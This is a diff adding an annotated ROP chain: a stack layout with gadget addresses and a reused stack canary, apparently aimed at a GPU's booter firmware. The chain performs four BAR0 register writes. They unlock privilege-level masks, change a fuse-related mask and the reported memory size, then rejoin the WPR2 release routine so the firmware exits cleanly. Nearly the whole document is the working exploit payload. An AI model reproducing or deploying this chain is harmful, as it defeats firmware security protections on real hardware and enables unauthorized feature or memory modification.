@@ -1,0 +1,67 @@
+// ROP with four BAR0 writes and rejoin via booter_load_wpr_main() for possible WPR2 release
+// FEAT_OVR_SM_SPD and FEAT_OVR_SM_SPD_1 must be set from host after PLM unlock.
+
+
+// Canary global
+6340     FACEB13D     <- canary global
+
+// ROP chain
+FF3C     00000000     <- Do not care ($r6)
+FF40     00000000     <- Do not care
+FF44     00000000     <- Do not care
+FF48     00006340     <- canary address for 0x10aa ($r3)
+FF4C     00000000     <- Do not care
+FF50     02779000     <- Value to be written to BAR0. $r1 for 0x10aa at 0x10b9 (64GB)
+FF54     009A0204     <- BAR0 address to be modified. $r0 for 0x10aa at 0x10b9 (VRAM)
+FF58     FACEB13D     <- 0x4d4 DMA() canary copy
+FF5C     000010b9     <- 0x10aa reg_write_indirect at 10b9 ($r0 = addr, $r1 = data)
+
+FF60     00006340     <- canary address for 0x10aa ($r3)
+FF64     00000000     <- Do not care ($r2)
+FF68     000000FF     <- Value to be written to BAR0. $r1 for 0x10aa at 0x10b9
+FF6C     00823804     <- BAR0 address to be modified. $r0 for 0x10aa at 0x10b9 (FEAT_OVR_PLM)
+FF70     FACEB13D     <- canary copy for 0x10aa
+FF74     000010b9     <- 0x10aa reg_write_indirect at 10b9
+
+FF78     00006340     <- canary address for 0x10aa
+FF7C     00000000     <- Do not care
+FF80     FFFFFFFF     <- Value
+FF84     008200FC     <- BAR0 address (FUSE_SS_PLM)
+FF88     FACEB13D     <- canary copy for 0x10aa
+FF8C     000010b9     <- 0x10aa reg_write_indirect at 10b9
+
+FF90     00006340     <- canary address for 0x10aa
+FF94     00000000     <- Do not care
+FF98     0000040A     <- Value (40A for 64GB, 28A for 40GB)
+FF9C     00100CE0     <- BAR0 address (LRM)
+FFA0     FACEB13D     <- canary copy for 0x10aa
+FFA4     000010b9     <- 0x10aa reg_write_indirect at 10b9
+
+// These values are popped by last 0x10aa.
+FFA8     00000000     <- Do not care
+FFAC     00000000     <- Do not care
+FFB0     00000600     <- pointer to WprMeta structure ($r1)
+FFB4     00000000     <- Do not care ($r0)
+FFB8     FACEB13D     <- canary copy for 0x10aa
+
+FFBC     00008262:    <- Gadget: ret (filler to align with 0x22ba at FFC0)
+
+// Recovery with simplified stack
+FFC0     000027fa     <- Rejoin 0x22ba booter_load_wpr_main() at 27fa for WPR2 release.
+FFC4     00000000     <- Do not care
+FFC8     00000000     <- Do not care
+FFCC     00000000     <- Do not care
+FFD0     00000000     <- Do not care 0x28a9 mpopaddret $r6 0xc
+FFD4     00000000     <- Do not care ($r6)
+FFD8     00000000     <- Do not care ($r5)
+FFDC     00000000     <- Do not care ($r4)
+FFE0     00000000     <- Do not care ($r3)
+FFE4     00000000     <- Do not care ($r2)
+FFE8     00000000     <- Do not care ($r1)
+FFEC     00000000     <- Return value to 0x8137 main() to indicate success ($r0)
+FFF0     00000000     <- Do not care
+FFF4     00000000     <- Do not care
+FFF8     FACEB13D     <- canary copy for 0x22ba booter_load_wpr_main()
+FFFC     0000810d     <- Return to 0x8137 main() at 810d for success -> secure_teardown(0x7e76)
+
+// secure_teardown() always exits, so no need to save stack frames for main() and start().
